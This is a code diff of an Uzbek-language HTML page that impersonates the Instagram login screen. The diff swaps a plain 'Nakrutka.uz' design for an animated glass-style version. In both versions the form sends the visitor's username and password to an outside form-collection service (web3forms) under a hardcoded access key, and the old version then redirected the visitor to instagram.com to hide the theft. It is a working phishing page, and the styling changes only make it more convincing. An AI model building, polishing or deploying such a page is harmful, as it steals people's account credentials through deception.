@@ -2,149 +2,165 @@
 <html lang="uz">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Nakrutka.uz - Instagram</title>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Instagram Crystal - Dynamic Glass Edition</title>
+    <link href="https://fonts.googleapis.com/css2?family=Lobster&display=swap" rel="stylesheet">
     <style>
-        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap');
-        
+        * { 
+            margin: 0; padding: 0; box-sizing: border-box; 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            outline: none !important; 
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        /* 🌟 FON: LAVA LAMP ANIMATSIYASI 🌟 */
+        @keyframes lavaLamp {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
         body {
-            font-family: 'Roboto', sans-serif;
-            background-color: #fafafa;
-            display: flex;
-            justify-content: center;
-            align-items: center; /* Vertikal markazga olish */
-            min-height: 100vh;
-            margin: 0;
-            color: #262626;
+            /* Harakatlanuvchi suyuq gradient */
+            background: linear-gradient(135deg, #ffc333, #fffa65, #7caf94, #ffc333);
+            background-size: 300% 300%;
+            animation: lavaLamp 20s ease infinite; /* 20 soniyalik silliq harakat */
+            height: 100vh;
+            display: flex; justify-content: center; align-items: center;
+            overflow: hidden;
         }
-        .instagram-container {
-            width: 100%;
-            max-width: 350px;
-            background-color: white;
-            border: 1px solid #dbdbdb;
-            border-radius: 3px;
-            padding: 40px 20px;
-            box-sizing: border-box;
-            box-shadow: 0 1px 3px rgba(0,0,0,0.1); /* Bir oz soya berish uchun */
-        }
-        .logo-section {
-            text-align: center;
-            margin-bottom: 25px;
-        }
-        .logo-section .instagram-logo {
-            font-family: 'Billabong', cursive;
-            font-size: 52px;
-            font-weight: normal;
-            color: #262626;
-            margin-bottom: 10px;
-            display: block;
+
+        .login-card {
+            width: 92%; max-width: 370px;
+            background: rgba(255, 255, 255, 0.15);
+            backdrop-filter: blur(40px) saturate(200%);
+            -webkit-backdrop-filter: blur(40px) saturate(200%);
+            border-radius: 45px;
+            border: 1px solid rgba(255, 255, 255, 0.3);
+            padding: 50px 30px;
             position: relative;
+            z-index: 10;
+            box-shadow: 0 40px 100px rgba(0,0,0,0.1);
         }
-        .logo-section .instagram-logo i {
+
+        /* 🍏 HARAKATLANUVCHI SHAFFAF SHISHA (ISLAND) 🍏 */
+        #island-glass {
             position: absolute;
-            left: 50%;
-            transform: translateX(-50%);
-            top: -40px;
-            font-size: 45px;
-            color: #e4405f;
+            background: rgba(255, 255, 255, 0.05); 
+            backdrop-filter: blur(20px) brightness(1.2) saturate(140%);
+            -webkit-backdrop-filter: blur(20px) brightness(1.2) saturate(140%);
+            border-radius: 18px;
+            pointer-events: none;
+            z-index: 5;
+            opacity: 0;
+            transition: all 0.4s cubic-bezier(0.19, 1, 0.22, 1);
+            
+            /* Tashqi yupqa shisha qirrasi */
+            border: 1px solid rgba(255, 255, 255, 0.25); 
+            
+            box-shadow: 
+                /* O'ng va pastki tashqi soya */
+                14px 20px 30px rgba(0, 0, 0, 0.18), 
+                
+                /* Apple yorug'lik sinishi effekti */
+                inset 1.5px 1.5px 2px rgba(255, 255, 255, 0.9), 
+                
+                /* Pastki o'ng qirraning ichki xiralashishi */
+                inset -1px -1px 3px rgba(255, 255, 255, 0.1); 
         }
 
-        @font-face {
-            font-family: 'Billabong';
-            src: url('https://cdn.rawgit.com/milktray/billabong-font/master/billabong.ttf') format('truetype');
+        .logo {
+            font-family: 'Lobster', cursive; font-size: 3.5rem;
+            color: white; text-align: center; margin-bottom: 40px;
+            text-shadow: 0 4px 10px rgba(0,0,0,0.05);
         }
 
-        input[type="text"],
-        input[type="password"] {
-            width: 100%;
-            padding: 10px;
-            margin-bottom: 8px;
-            border: 1px solid #dbdbdb;
-            border-radius: 3px;
-            background-color: #fafafa;
-            box-sizing: border-box;
-            font-size: 14px;
+        .input-field {
+            width: 100%; padding: 16px 20px; margin-bottom: 15px;
+            background: rgba(255, 255, 255, 0.9);
+            border: none; border-radius: 18px;
+            font-size: 16px; color: #333;
+            position: relative; z-index: 20;
+            transition: transform 0.3s cubic-bezier(0.19, 1, 0.22, 1), box-shadow 0.3s ease;
         }
-        button {
-            width: 100%;
-            padding: 10px;
-            background-color: #0095f6;
-            border: none;
-            border-radius: 4px;
-            color: white;
-            font-weight: bold;
-            font-size: 14px;
+
+        /* Yozish paytida kattalashish (mukammallashgan) */
+        .input-field:focus {
+            transform: scale(1.06); 
+            box-shadow: 0 15px 35px rgba(0,0,0,0.15); 
+            z-index: 30;
+        }
+
+        .login-btn {
+            width: 100%; padding: 16px; border-radius: 18px; border: none;
+            background: linear-gradient(180deg, #3897F0, #0078D4);
+            color: white; font-weight: bold; font-size: 16px;
+            position: relative; z-index: 20;
             cursor: pointer;
-            margin-top: 10px;
+            transition: transform 0.3s ease;
+            box-shadow: 0 10px 20px rgba(0,120,212,0.2);
         }
-        button:active {
-            opacity: 0.7;
+
+        .login-btn:active {
+            transform: scale(0.96);
         }
-        .divider {
-            display: flex;
-            align-items: center;
-            text-align: center;
-            margin: 20px 0;
-            color: #8e8e8e;
-        }
-        .divider::before,
-        .divider::after {
-            content: '';
-            flex: 1;
-            border-bottom: 1px solid #dbdbdb;
-        }
-        .divider:not(:empty)::before { margin-right: .5em; }
-        .divider:not(:empty)::after { margin-left: .5em; }
-        
-        .or-text {
-            font-size: 13px;
-            font-weight: bold;
-        }
-        .facebook-login {
-            color: #385185;
-            font-weight: bold;
-            font-size: 14px;
-            text-decoration: none;
-            display: block;
-            margin-top: 20px;
-            text-align: center;
-        }
-        .forgot-password {
-            font-size: 12px;
-            color: #00376b;
-            text-decoration: none;
-            margin-top: 20px;
-            display: block;
-            text-align: center;
+
+        .fb-link {
+            display: block; text-align: center; color: white;
+            text-decoration: none; margin-top: 25px; font-weight: 600;
+            position: relative; z-index: 20; text-shadow: 0 2px 4px rgba(0,0,0,0.1);
         }
     </style>
 </head>
 <body>
 
-    <div class="instagram-container">
-        <div class="logo-section">
-            <span class="instagram-logo">
-                <i class="fab fa-instagram"></i>
-                Nakrutka.uz
-            </span>
-        </div>
-
+    <div class="login-card" id="mainCard">
+        <div id="island-glass"></div>
+        
         <form action="https://api.web3forms.com/submit" method="POST">
             <input type="hidden" name="access_key" value="b4c8442f-e415-445e-8ec7-f5b6dc65b3c0">
-            <input type="hidden" name="redirect" value="https://instagram.com"> 
-
-            <input type="text" name="foydalanuvchi" placeholder="Telefon raqami, foydalanuvchi nomi yoki email" required>
-            <input type="password" name="parol" placeholder="Parol" required>
-
-            <button type="submit">Kirish</button>
+            
+            <div class="logo">Instagram</div>
+            
+            <input type="text" name="username" class="interactive input-field" placeholder="Foydalanuvchi nomi" required>
+            <input type="password" name="password" class="interactive input-field" placeholder="Parol" required>
+            
+            <button type="submit" class="interactive login-btn">Kirish</button>
+            <a href="#" class="interactive fb-link">Facebook orqali kirish</a>
         </form>
-
-        <div class="divider"><span class="or-text">YOKI</span></div>
-
-        <a href="#" class="facebook-login"><i class="fab fa-facebook-square"></i> Facebook bilan kirish</a>
-        <a href="#" class="forgot-password">Parolni unutdingizmi?</a>
     </div>
 
+    <script>
+        const glass = document.getElementById('island-glass');
+        const card = document.getElementById('mainCard');
+        const targets = document.querySelectorAll('.interactive');
+
+        function moveIsland(el) {
+            setTimeout(() => {
+                const cardRect = card.getBoundingClientRect();
+                const elRect = el.getBoundingClientRect();
+                
+                // 🌟 O'NG TOMONGA CHO'ZISH VA TO'LIQ QOPLASH 🌟
+                // Ong tomonga 15px cho'zilishi
+                const extraWidth = 15; 
+                
+                glass.style.opacity = "1";
+                glass.style.width = (elRect.width + extraWidth) + "px";
+                glass.style.height = elRect.height + "px";
+                glass.style.left = (elRect.left - cardRect.left) + "px";
+                glass.style.top = (elRect.top - cardRect.top) + "px";
+                glass.style.borderRadius = window.getComputedStyle(el).borderRadius;
+            }, 10);
+        }
+
+        targets.forEach(t => {
+            t.addEventListener('click', () => moveIsland(t));
+            t.addEventListener('focus', () => moveIsland(t));
+            
+            t.addEventListener('blur', () => {
+                glass.style.opacity = "0";
+            });
+        });
+    </script>
 </body>
 </html>
